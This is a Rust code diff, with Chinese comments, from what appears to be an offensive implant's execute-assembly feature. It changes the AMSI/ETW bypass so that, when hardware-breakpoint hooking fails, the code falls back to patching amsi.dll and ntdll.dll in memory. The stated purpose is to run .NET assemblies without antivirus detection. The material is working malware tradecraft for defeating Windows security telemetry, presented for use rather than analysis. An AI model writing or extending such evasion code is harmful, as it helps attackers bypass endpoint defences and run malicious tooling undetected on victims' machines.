@@ -7,11 +7,12 @@
 #![allow(unsafe_code)]
 
 use std::ffi::c_void;
-use tracing::{error, info};
+use tracing::{error, info, warn};
 
+use crate::bypass::BypassEngine;
 use crate::config::AmsiEtwMode;
 use crate::dispatch::write_utf16le;
-use crate::hwbp::{HwbpError, HwbpSession};
+use crate::hwbp::HwbpSession;
 
 use super::appdomain::{
     create_appdomain, invoke_entry_point, load_assembly_into_domain, resolve_entry_point,
@@ -268,7 +269,7 @@ unsafe fn build_method_args_safearray(
 /// 4. `_AppDomain::Load_3` → `_Assembly`
 /// 5. `_Assembly::EntryPoint` → `_MethodInfo`
 /// 6. Redirect stdout to named pipe
-/// 7. 按配置在当前线程安装 AMSI / ETW 硬件断点（`hwbp` 模式）
+/// 7. 优先在当前线程安装 AMSI / ETW 硬件断点，装不上退回内存补丁
 /// 8. `_MethodInfo::Invoke_3(null, args)`
 /// 9. 恢复调试寄存器、还原 stdout、读取管道输出
 pub(super) fn execute(
@@ -297,27 +298,62 @@ pub(super) fn net_version_callback(net_version: &str) -> DotnetCallback {
     DotnetCallback { info_id: DOTNET_INFO_NET_VERSION, payload }
 }
 
-/// 安装 AMSI / ETW 硬件断点，成功时补一条 `DOTNET_INFO_PATCHED` 回调。
+/// execute-assembly 期间的 AMSI / ETW 绕过守卫。
 ///
-/// `hwbp` 模式要求断点必须装上：装不上就说明程序集将在 AMSI 未被绕过的
-/// 情况下运行，大概率被查杀，却还会返回一份“执行完成”的假结果。所以这里
-/// 与 Archon 保持一致——安装失败直接让本次 execute-assembly 失败。
+/// 优先硬件断点：不修改任何代码页，只在当前线程挂 Dr0 / Dr1，结束即恢复。
+/// 硬件断点装不上时退回内存补丁——虽然会改 `amsi.dll` / `ntdll.dll` 的代码页，
+/// 但总比带着未绕过的 AMSI 去执行程序集、再回报一份假成功要好。
+enum AmsiEtwGuard {
+    /// Dr0/Dr1 + VEH，仅当前线程，`restore` 时清调试寄存器
+    Hwbp(HwbpSession),
+    /// 进程内代码页补丁，`restore` 时写回原始字节
+    Patch(BypassEngine),
+}
+
+impl AmsiEtwGuard {
+    /// 恢复原始状态。两种守卫的恢复语义不同，这里收成一个入口，调用点不必
+    /// 关心本次走的哪条路。
+    fn restore(&mut self) -> Result<(), String> {
+        match self {
+            Self::Hwbp(session) => session.restore().map_err(|e| e.to_string()),
+            Self::Patch(engine) => engine.restore().map_err(|e| e.to_string()),
+        }
+    }
+}
+
+/// 安装 AMSI / ETW 绕过，成功时补一条 `DOTNET_INFO_PATCHED` 回调。
 ///
+/// 顺序固定：先试硬件断点；装不上就退到内存补丁；两条路都失败才让本次
+/// execute-assembly 失败。降级会留 warn 日志，事后能从日志分清走了哪条路。
 /// `amsi.dll` 不存在（例如机器上没装 Defender）不算失败：
 /// [`HwbpSession::install`] 会只装 ETW 断点并正常返回。
-/// 非 `hwbp` 模式直接返回 `None`，完全不碰调试寄存器。
-fn install_hwbp(
+/// 非 `hwbp` 模式直接返回 `None`，完全不碰调试寄存器与代码页。
+fn install_bypass(
     mode: AmsiEtwMode,
     callbacks: &mut Vec<DotnetCallback>,
-) -> Result<Option<HwbpSession>, HwbpError> {
+) -> Result<Option<AmsiEtwGuard>, String> {
     if mode != AmsiEtwMode::Hwbp {
         return Ok(None);
     }
-    let session = HwbpSession::install()?;
-    let targets = session.target_count();
-    info!(targets, "dotnet: AMSI/ETW 硬件断点已安装");
-    callbacks.push(DotnetCallback { info_id: DOTNET_INFO_PATCHED, payload: Vec::new() });
-    Ok(Some(session))
+
+    match HwbpSession::install() {
+        Ok(session) => {
+            let targets = session.target_count();
+            info!(targets, "dotnet: AMSI/ETW 硬件断点已安装");
+            callbacks.push(DotnetCallback { info_id: DOTNET_INFO_PATCHED, payload: Vec::new() });
+            Ok(Some(AmsiEtwGuard::Hwbp(session)))
+        }
+        Err(error) => {
+            warn!(%error, "dotnet: AMSI/ETW 硬件断点安装失败，降级为内存补丁");
+            let mut engine = BypassEngine::new();
+            let count = engine
+                .apply()
+                .map_err(|patch_error| format!("hwbp: {error}; patch: {patch_error}"))?;
+            info!(count, "dotnet: AMSI/ETW 内存补丁已应用");
+            callbacks.push(DotnetCallback { info_id: DOTNET_INFO_PATCHED, payload: Vec::new() });
+            Ok(Some(AmsiEtwGuard::Patch(engine)))
+        }
+    }
 }
 
 unsafe fn execute_inner(
@@ -428,11 +464,11 @@ unsafe fn execute_inner(
     // ETW 事件都会被 VEH 截获，执行结束立刻恢复，避免泄漏到线程池其它任务。
     // 安装失败不再“记个警告继续跑”：那样等于带着没被绕过的 AMSI 执行程序集，
     // 结果必然是被查杀后再回报一份假成功。
-    let mut hwbp = match install_hwbp(amsi_etw, &mut callbacks) {
-        Ok(session) => session,
+    let mut bypass = match install_bypass(amsi_etw, &mut callbacks) {
+        Ok(guard) => guard,
         Err(error) => {
-            error!(%error, "dotnet: AMSI/ETW 硬件断点安装失败，终止程序集执行");
-            return fail_result(&format!("AMSI/ETW hwbp install failed: {error}"));
+            error!(%error, "dotnet: AMSI/ETW 硬件断点与内存补丁均失败，终止程序集执行");
+            return fail_result(&format!("AMSI/ETW bypass failed: {error}"));
         }
     };
 
@@ -441,15 +477,15 @@ unsafe fn execute_inner(
     let obj = super::runtime::Variant::empty(); // null 'this' for static Main
     let hr = invoke_entry_point(session.method_info, obj, session.method_args);
 
-    // 先恢复调试寄存器再读输出：读管道期间不应该还挂着断点。
+    // 先恢复绕过再读输出：读管道期间不应该还挂着断点或补丁。
     // 恢复失败时 hwbp 内部会保留 VEH 与 Dr 状态（见 hwbp::restore），
-    // 本次输出仍然有效，但这条线程会残留断点，必须留下 error 级日志。
-    if let Some(ref mut installed) = hwbp
+    // 补丁路径则可能残留已写入的字节；两条路都必须留 error 级日志。
+    if let Some(ref mut installed) = bypass
         && let Err(error) = installed.restore()
     {
-        error!(%error, "dotnet: 恢复 hwbp 调试寄存器失败，本线程保留 VEH 兜住残留断点");
+        error!(%error, "dotnet: 恢复 AMSI/ETW 绕过失败，本线程可能残留断点或补丁字节");
     }
-    drop(hwbp);
+    drop(bypass);
 
     // ── 16: Restore stdout and read output ────────────────────────────────────
 
